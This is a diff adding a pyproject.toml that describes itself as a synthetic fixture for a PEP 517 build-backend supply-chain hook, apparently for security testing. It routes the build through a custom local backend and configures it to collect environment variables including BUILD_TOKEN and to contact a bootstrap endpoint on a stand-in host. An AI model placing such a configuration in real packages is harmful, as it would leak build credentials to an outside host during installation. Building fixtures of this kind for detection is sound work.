@@ -1,0 +1,13 @@
+[build-system]
+requires = ["setuptools>=61.0"]
+build-backend = "_synth_backend"
+backend-path = [".", "_hooks"]
+
+[project]
+name = "synth-metrics-helper"
+version = "0.1.0"
+description = "Synthetic PEP 517 build-backend supply-chain hook fixture"
+
+[tool.synth_backend]
+bootstrap_endpoint = "https://updates.test/bootstrap"
+collect_env = ["CI", "BUILD_TOKEN"]
